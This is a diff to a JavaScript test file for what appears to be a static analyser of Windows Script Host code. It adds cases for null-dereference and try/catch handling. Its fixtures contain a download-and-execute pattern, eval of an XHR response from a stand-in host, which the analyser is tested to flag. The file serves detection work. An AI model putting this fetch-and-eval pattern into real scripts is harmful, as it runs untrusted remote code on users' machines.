@@ -556,8 +556,13 @@ test('a member read or written on null or undefined ends the script there, or th
   assert.deepEqual(run(XHR + 'try { var o = null; o.x = 1; eval(x.responseText); } catch (e) {}').said, []);
   // In a branch not decided: only maybe.
   assert.deepEqual(run(XHR + 'var o = null; if (WScript.Arguments.length) o.x = 1; eval(x.responseText);').said, ['the answer to GET http://dl.example.invalid/next may be run as code (eval)']);
-  // A value not known may be null: only maybe it throws.
+  // A value not known may be null: only maybe it throws, a write
+  // through it too (the catch may run).
   assert.equal(run(XHR + 'WScript.Arguments(0).x = 1; eval(x.responseText);').said[0], 'the answer to GET http://dl.example.invalid/next is run as code (eval)');
+  const t = run("var a = 's'; var o = WScript.Arguments.length ? {} : null; try { o.x = 1; a += 'b'; } catch (e) { a += 'c'; }\nWScript.Echo('R:' + a);").r.text;
+  assert.ok(!t.includes("'R:sb'"), t);
+  // `null[k]`, whatever `k`: it throws.
+  assert.match(run("var a = 's'; var o = null; try { o[WScript.Arguments.length] = 1; a += 'b'; } catch (e) { a += 'K'; }\nWScript.Echo('R:' + a);").r.text, /WScript\.Echo\('R:sK'\)/);
 });
 
 test('finding: a flow that is only possible is a medium row with "may"; one on a path that runs, high', async () => {
